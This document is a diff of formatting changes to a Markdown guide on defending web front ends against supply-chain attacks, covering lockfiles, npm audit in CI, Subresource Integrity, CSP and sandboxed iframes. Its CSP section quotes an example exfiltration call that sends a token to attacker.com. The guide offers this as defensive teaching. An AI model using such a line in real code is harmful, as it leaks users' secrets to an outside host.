@@ -56,7 +56,6 @@ Always commit `package-lock.json`, `yarn.lock`, or `pnpm-lock.yaml`. Avoid wildc
     "dompurify": "3.1.5"
   }
 }
-
 ```
 
 #### 2. Enforce Lockfile Integrity in CI Builds
@@ -85,9 +84,9 @@ name: Dependency Security Audit
 
 on:
   push:
-    branches: [ main ]
+    branches: [main]
   pull_request:
-    branches: [ main ]
+    branches: [main]
 
 jobs:
   audit:
@@ -98,12 +97,11 @@ jobs:
       - name: Setup Node.js
         uses: actions/setup-node@v4
         with:
-          node-version: '20'
+          node-version: "20"
 
       # Fail build if dependencies contain High or Critical vulnerabilities
       - name: Run Audit
         run: npm audit --audit-level=high
-
 ```
 
 ---
@@ -114,12 +112,11 @@ If your front-end imports third-party scripts from external CDNs (e.g., Google A
 
 ```html
 <!-- HTML template in your front-end repository -->
-<script 
-  src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.3/dist/js/bootstrap.bundle.min.js" 
-  integrity="sha384-YvpcrYf0tY3lHB60NNkmXc5s9fDVZLESaAA55NDzOxhy9GkcIdslK1eN7N6jIeHz" 
-  crossorigin="anonymous">
-</script>
-
+<script
+  src="https://cdn.jsdelivr.net/npm/bootstrap@5.3.3/dist/js/bootstrap.bundle.min.js"
+  integrity="sha384-YvpcrYf0tY3lHB60NNkmXc5s9fDVZLESaAA55NDzOxhy9GkcIdslK1eN7N6jIeHz"
+  crossorigin="anonymous"
+></script>
 ```
 
 ---
@@ -134,7 +131,7 @@ Content-Security-Policy: default-src 'self'; script-src 'self' https://js.stripe
 
 ```
 
-* **How it defends:** If an `npm` dependency is infected with telemetry exfiltration code trying to `fetch('[https://attacker.com/steal?data=](https://attacker.com/steal?data=)' + token)`, the browser blocks the network call because `[https://attacker.com](https://attacker.com)` is not in `connect-src`.
+- **How it defends:** If an `npm` dependency is infected with telemetry exfiltration code trying to `fetch('[https://attacker.com/steal?data=](https://attacker.com/steal?data=)' + token)`, the browser blocks the network call because `[https://attacker.com](https://attacker.com)` is not in `connect-src`.
 
 ---
 
@@ -142,7 +139,7 @@ Content-Security-Policy: default-src 'self'; script-src 'self' https://js.stripe
 
 When integrating heavy third-party vendor components (e.g., chat widgets, 3D viewers, feedback tools), render them inside a sandboxed `<iframe>` to isolate their execution context from your main application DOM and memory space.
 
-```tsx
+```js
 // src/components/VendorWidgetSandbox.tsx
 import React from 'react';
 
